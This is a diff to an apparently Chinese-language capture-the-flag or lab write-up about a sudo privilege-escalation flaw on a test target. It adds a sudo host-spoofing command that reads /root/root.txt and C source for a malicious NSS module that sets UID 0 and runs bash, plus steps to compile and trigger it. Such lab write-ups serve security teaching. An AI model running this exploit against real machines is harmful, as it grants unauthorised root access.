@@ -133,6 +133,7 @@ sudo 的 `-h` / `--host` 参数用于在列出权限时指定要查询的主机�
 ```bash
 sudo -h offramp.expressway.trytopwn.test id
 sudo -h offramp.expressway.trytopwn.test -i
+sudo -h offramp.expressway.trytopwn.test -n /bin/sh -c 'id -u; cat /root/root.txt'
 ```
 
 实际命令仍在当前容器中执行；被伪造的是 sudo 用于授权判断的主机身份，而不是网络连接目标。若成功，`id` 会显示 UID 0。这个区别很重要：该漏洞不是通过 SSH 到达另一台主机，也不是把 `offramp` 解析成新的 IP，而是本地 sudo 对主机策略作出了错误的授权决定。
@@ -161,7 +162,22 @@ libnss_/
 passwd: /ttp
 ```
 
-glibc 会尝试加载相应的 `libnss_/ttp.so.2`。当共享库被加载时，它的初始化函数会在 sudo 仍以 root 权限处理策略的阶段执行。测试用模块会建立一个受控的 root 证明文件，用来验证是否确实跨越了权限边界；它不是靶机运行时预置的 Flag 读取接口。
+glibc 会尝试加载相应的 `libnss_/ttp.so.2`。当共享库被加载时，它的初始化函数会在 sudo 仍以 root 权限处理策略的阶段执行。测试用模块会建立一个受控的 root 证明文件，用来验证是否确实跨越了权限边界；它不是靶机运行时预置的 Flag 读取接口。对应的核心结构可以简化为：
+
+```c
+#include <unistd.h>
+
+void expressway_root_proof(void) {
+    setreuid(0, 0);
+    setregid(0, 0);
+    chdir("/");
+    execl("/bin/bash", "/bin/bash", "-c",
+          "cat /root/root.txt > /tmp/expressway-root-proof",
+          (char *)NULL);
+}
+```
+
+将该代码编译为 `libnss_/ttp.so.2`，并通过链接器的初始化函数选项指定 `expressway_root_proof`。当 sudo 处理用户控制的 NSS 配置并加载该模块时，初始化函数就会运行。实际验收脚本还会将输出写入受控证明文件，并由攻击容器读取验证。
 
 触发动作是：
 
